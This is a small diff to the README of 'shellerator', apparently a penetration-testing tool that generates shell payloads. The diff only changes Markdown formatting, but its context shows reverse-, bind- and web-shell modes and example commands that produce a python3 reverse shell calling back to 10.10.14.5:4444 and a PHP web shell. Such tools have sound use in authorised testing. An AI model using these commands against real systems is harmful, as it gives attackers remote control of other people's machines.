@@ -37,7 +37,7 @@ shellerator -l
 ## Core Flags
 
 | Flag | Purpose |
-| ------|---------|
+| ------ | --------- |
 | `-r` | Reverse-shell mode |
 | `-b` | Bind-shell mode |
 | `-w` | Web-shell mode |
@@ -53,11 +53,13 @@ shellerator -l
 ## Common Workflows
 
 **Quick payload for exploit:**
+
 ```bash
 shellerator -r -t python3 -lh 10.10.14.5 -lp 4444
 ```
 
 **Generate PHP web shell quickly:**
+
 ```bash
 shellerator -w -t php
 ```
